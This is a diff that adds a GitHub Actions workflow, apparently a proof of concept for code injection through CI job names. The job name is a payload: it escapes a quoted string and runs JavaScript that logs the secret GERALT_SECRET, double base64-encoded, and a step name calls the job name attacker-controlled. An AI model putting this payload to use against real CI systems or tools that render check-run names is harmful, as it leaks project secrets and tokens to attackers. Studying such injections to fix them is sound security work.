@@ -1,0 +1,15 @@
+name: CI Check
+
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+
+jobs:
+  check:
+    name: "x\";console.log('GERALT_LEAKED_TOKEN='+btoa(btoa(process.env.GERALT_SECRET)));throw 1;//"
+    runs-on: [ubuntu-latest]
+    steps:
+      - name: Complete the check run with the attacker-controlled job name
+        run: |
+          echo "completing check run"
+          exit 1
